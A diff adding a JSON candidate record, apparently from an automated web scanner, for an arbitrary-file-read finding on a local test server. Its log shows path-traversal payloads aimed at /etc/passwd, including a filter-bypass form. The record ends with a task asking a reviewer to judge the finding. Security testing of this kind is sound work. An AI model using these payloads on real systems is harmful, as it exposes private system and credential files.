@@ -1,0 +1,58 @@
+{
+  "candidate_id": "cand-0012-http-127-0-0-1-61843-post-php-id-scriptkiddie-ph",
+  "vuln_class": "ArbitraryFileRead",
+  "target": "http://127.0.0.1:61843",
+  "surface": "http://127.0.0.1:61843/post.php?id=ScriptKiddie.php",
+  "parameter": "id",
+  "summary": "ArbitraryFileRead candidate from differential_probe: ArbitraryFileRead",
+  "score": 0.88,
+  "evidence_ids": [
+    "evi-20261018070956-57d061"
+  ],
+  "missing": [],
+  "state": "discovered",
+  "source": "evidence",
+  "support_count": 1,
+  "source_tools": [
+    "differential_probe"
+  ],
+  "signal_types": [
+    "diff_finding"
+  ],
+  "deterministic_evidence_score": 0.15,
+  "evidence_slices": [
+    {
+      "evidence_id": "evi-20261018070956-57d061",
+      "tool": "differential_probe",
+      "target": "http://127.0.0.1:61843/post.php?id=ScriptKiddie.php",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:61843/post.php?id=ScriptKiddie.php",
+        "path": null,
+        "params": null,
+        "parameter": "id",
+        "location": "query",
+        "baseline_value": "ScriptKiddie.php",
+        "template_id": null,
+        "data_keys": [],
+        "json_keys": []
+      },
+      "exit_code": 0,
+      "observations": [
+        {
+          "type": "diff_finding",
+          "value": "ArbitraryFileRead",
+          "confidence": 0.9,
+          "status": "confirmed"
+        }
+      ],
+      "stdout_excerpt": "baseline id='ScriptKiddie.php' -> 200 (14ms, 7967b) test id=\"ScriptKiddie.php'\" -> 200 (201ms, 5326b) diff=[] test id='SAGE_DIFF_MARK7' -> 200 (1797ms, 5326b) diff=[] test id='../../../../etc/passwd' -> 200 (803ms, 5326b) diff=[] test id='....\\\\/....\\\\/....\\\\/....\\\\/etc/passwd' -> 200 (186ms, 6226b) diff=['ArbitraryFileRead'] boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> []",
+      "stderr_excerpt": "",
+      "deterministic_score": 0.15,
+      "score_reasons": [
+        "step succeeded"
+      ]
+    }
+  ],
+  "baron_task": "Judge whether this candidate is a real issue, a false positive, or needs a specific next probe."
+}
